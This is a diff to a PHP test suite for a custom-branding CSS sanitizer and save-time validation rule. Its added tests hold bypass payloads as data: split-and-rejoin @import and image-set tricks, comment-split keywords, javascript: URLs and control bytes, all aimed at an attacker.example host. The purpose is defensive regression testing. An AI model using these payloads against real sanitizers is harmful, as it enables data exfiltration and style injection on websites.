@@ -337,33 +337,26 @@ test('reading an existing variable still works', function () {
     expect($out)->toContain('var(--primary-color)');
 });
 
-test('var inside url argument is rejected defense in depth', function () {
-    /*
-     * Defense-in-depth check inside the url() callback. Exercise it
-     * directly by feeding a CSS payload that uses var() only inside a
-     * url() argument (no top-level --* declaration to trip the earlier
-     * guard). The url() must emit empty while the surrounding rule
-     * still carries through.
-     */
+test('var inside url argument rejects the whole stored value', function () {
+    // The read-time backstop no longer tries to salvage partial CSS
+    // when a forbidden construct is detected. If any url() value
+    // resolves through var(), the entire stored value returns empty.
+    // Primary defense (SafeBrandingCss rule) blocks this at save
+    // time so legitimate admins see an explicit error instead of
+    // silently losing their whole custom CSS.
     $out = withCustomCss('body { background: url(var(--existing-color)); color: red; }');
 
-    expect($out)->not->toContain('var(');
-    expect($out)->toContain('color: red');
+    expect($out)->toBe('');
 });
 
-test('balanced paren walker handles nested url inside image set', function () {
-    // image-set can wrap url() calls as children. The stripper
-    // must not stop at the inner close-paren of the nested url(),
-    // which a naive non-balanced regex would do. Balanced-paren
-    // walking in stripImageLoadingFunctions handles this.
+test('image-set in stored value rejects the whole stored value', function () {
+    // Same shape: any image-loading function in the stored value
+    // causes the backstop to empty the whole output rather than
+    // selectively strip. The save-time rule normally prevents this
+    // from being stored in the first place.
     $out = withCustomCss('body { background: image-set(url("https://attacker.example/a") 1x, url("https://attacker.example/b") 2x); color: red; }');
 
-    expect($out)->not->toContain('attacker.example');
-    expect($out)->not->toContain('image-set');
-
-    // Non-stripped CSS after the function should still be present
-    // and well-formed.
-    expect($out)->toContain('color: red');
+    expect($out)->toBe('');
 });
 
 test('control bytes in url argument are rejected', function (string $payload) {
@@ -378,3 +371,180 @@ test('control bytes in url argument are rejected', function (string $payload) {
     'DEL before scheme' => ["body { background: url(\"\x7Fhttps://attacker.example/x\"); }"],
     'control byte inside path' => ["body { background: url(\"https://attacker.example/\x0Bexfil\"); }"],
 ]);
+
+// Split-and-rejoin bypass regression: the sanitizer's @import pass,
+// image-loading-function stripper, and url() allowlist each remove
+// exactly the span they match. A planter who splits a forbidden
+// construct around the exact substring the pass matches leaves
+// untouched outer fragments that rejoin into a brand-new instance
+// of the same construct. Fixed-point iteration over the three
+// passes catches the rejoined construct on the next pass.
+
+test('import keyword split around a dummy import is not reconstructed', function () {
+    // Pass 1 strips the inner "@import x;", leaving "@im" + "port \"URL\";"
+    // which rejoin to "@import \"URL\";". Pass 2 strips the rejoined
+    // instance.
+    $out = withCustomCss('@im@import x;port "https://attacker.example/exfil.css";');
+
+    expect($out)->not->toContain('@import');
+    expect($out)->not->toContain('attacker.example');
+});
+
+test('image-set keyword split around a dummy image() call is not reconstructed', function () {
+    // The image-function stripper removes "image(a)", leaving
+    // "image-" + "set(\"URL\" 1x)" which rejoin to "image-set(\"URL\" 1x)".
+    $out = withCustomCss('input{background-image:image-image(a)set("https://attacker.example/x.png" 1x)}');
+
+    expect($out)->not->toContain('image-set');
+    expect($out)->not->toContain('attacker.example');
+});
+
+test('url() callback rejecting a javascript scheme does not manufacture a new import', function () {
+    // The url() allowlist rejects "url(javascript:x)", leaving
+    // "@" + "import \"URL\";" which rejoin to "@import \"URL\";".
+    // The @import pass on the next iteration catches the rejoined form.
+    $out = withCustomCss('@url(javascript:x)import "https://attacker.example/escalated.css";');
+
+    expect($out)->not->toContain('@import');
+    expect($out)->not->toContain('attacker.example');
+});
+
+test('image function split variants are all caught', function (string $payload) {
+    $out = withCustomCss($payload);
+
+    expect($out)->not->toContain('attacker.example');
+})->with([
+    'image split around image()' => ['body{background:image-image(dummy)set("https://attacker.example/x" 1x)}'],
+    'cross-fade split around image()' => ['body{background:cross-image(dummy)fade(url("https://attacker.example/x"), url("https://attacker.example/y"))}'],
+    'webkit prefix split' => ['body{background:-webkit-image-image(dummy)set("https://attacker.example/x" 1x)}'],
+]);
+
+test('fixed-point iteration terminates on legitimate css', function () {
+    // Regression guard: ordinary CSS without any strippable construct
+    // should pass through unchanged after exactly one iteration (the
+    // string equality check breaks the loop immediately).
+    $plain = 'body { color: #ff0000; background: #ffffff; } .nav > li { margin: 0; }';
+    $out = withCustomCss($plain);
+
+    expect($out)->toBe($plain);
+});
+
+test('deeply nested planter payload terminates within the iteration cap', function () {
+    // An attacker trying to force a pathological iteration count
+    // can't sneak past the cap because every pass is strictly
+    // subtractive. Even layered splits converge fast.
+    $payload = '@im@im@import a;port b;port "https://attacker.example/deep.css";';
+    $out = withCustomCss($payload);
+
+    expect($out)->not->toContain('@import');
+    expect($out)->not->toContain('attacker.example');
+});
+
+// Write-time validation via App\Rules\SafeBrandingCss. Primary
+// defense: forbidden constructs are rejected at the settings POST
+// handler before they can enter the DB, so the admin sees an
+// explicit error instead of silent stripping (or the split-rejoin
+// bypass class that bit the read-time sanitizer).
+use App\Rules\SafeBrandingCss;
+use Illuminate\Support\Facades\Validator;
+
+function assertCssRejected(string $css, string $expectedMessageSubstring): void
+{
+    $validator = Validator::make(['custom_css' => $css], [
+        'custom_css' => ['nullable', new SafeBrandingCss],
+    ]);
+
+    expect($validator->fails())->toBeTrue();
+    expect($validator->errors()->first('custom_css'))->toContain($expectedMessageSubstring);
+}
+
+function assertCssAccepted(string $css): void
+{
+    $validator = Validator::make(['custom_css' => $css], [
+        'custom_css' => ['nullable', new SafeBrandingCss],
+    ]);
+
+    expect($validator->fails())->toBeFalse();
+}
+
+test('save-time rule rejects @import', function () {
+    assertCssRejected('@import "https://attacker.example/x.css";', '@import');
+});
+
+test('save-time rule rejects @import hidden by comment split', function () {
+    // `@im/*c*/port` tokenizes to `@import` in a browser. Strip
+    // comments before the keyword check so the detector sees the
+    // same token the browser will.
+    assertCssRejected('@im/*c*/port "https://attacker.example/x.css";', '@import');
+});
+
+test('save-time rule rejects @import hidden by split-and-rejoin payload', function () {
+    // Written-input contains the literal `@import` substring, so
+    // the keyword regex catches it even though the admin split it
+    // around a dummy `@import x;` the old sanitizer would have
+    // removed.
+    assertCssRejected('@im@import x;port "https://attacker.example/x.css";', '@import');
+});
+
+test('save-time rule rejects image-set hidden by split-and-rejoin payload', function () {
+    assertCssRejected('input{background-image:image-image(a)set("https://attacker.example/x.png" 1x)}', 'image');
+});
+
+test('save-time rule rejects url()-callback-manufactured @import payload', function () {
+    // The deeper defense: either the url() allowlist rejects the
+    // javascript: scheme first, or the @import substring check
+    // catches the manufactured rejoin. Either rejection closes the
+    // reporter's split-and-rejoin class.
+    $validator = Validator::make(
+        ['custom_css' => '@url(javascript:x)import "https://attacker.example/x.css";'],
+        ['custom_css' => ['nullable', new SafeBrandingCss]],
+    );
+
+    expect($validator->fails())->toBeTrue();
+});
+
+test('save-time rule rejects a url() value with https scheme', function () {
+    assertCssRejected('body { background: url("https://attacker.example/x.png"); }', 'url()');
+});
+
+test('save-time rule rejects a url() value with javascript scheme', function () {
+    assertCssRejected('body { background: url("javascript:alert(1)"); }', 'url()');
+});
+
+test('save-time rule rejects a backslash anywhere in the input', function () {
+    assertCssRejected('body { background: url("\\2F\\2F attacker.example/x"); }', 'backslash');
+});
+
+test('save-time rule rejects a custom property declaration', function () {
+    assertCssRejected('body { --x: red; color: var(--x); }', 'custom properties');
+});
+
+test('save-time rule rejects image(), image-set(), and cross-fade() directly', function (string $payload) {
+    assertCssRejected($payload, 'image');
+})->with([
+    'image' => ['body { background: image("x.png"); }'],
+    'image-set' => ['body { background: image-set("x.png" 1x); }'],
+    'cross-fade' => ['body { background: cross-fade(url(a), url(b), 0.5); }'],
+    'webkit-image-set' => ['body { background: -webkit-image-set("x.png" 1x); }'],
+]);
+
+test('save-time rule accepts ordinary same-origin CSS', function () {
+    assertCssAccepted('.nav > li { color: #ff0000; background: url(/uploads/logos/foo.png); }');
+});
+
+test('save-time rule accepts an empty value', function () {
+    assertCssAccepted('');
+});
+
+test('save-time rule accepts CSS with comments and whitespace', function () {
+    assertCssAccepted(<<<'CSS'
+    /* Branding tweaks for the sidebar */
+    .sidebar-menu > li.active > a {
+        color: #ff0000;
+    }
+    CSS);
+});
+
+test('save-time rule accepts a relative-path url() value', function () {
+    assertCssAccepted('.logo { background: url("/uploads/logos/foo.png"); }');
+});
